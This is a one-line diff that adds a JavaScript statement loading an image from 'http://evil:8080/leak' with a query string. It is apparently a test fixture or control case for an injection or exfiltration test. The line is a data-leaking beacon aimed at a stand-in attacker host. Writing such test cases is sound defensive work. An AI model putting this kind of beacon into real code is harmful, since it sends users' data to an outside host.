@@ -1,0 +1,1 @@
+new Image().src='http://evil:8080/leak?second=normal-empty-NOT-poisoned';
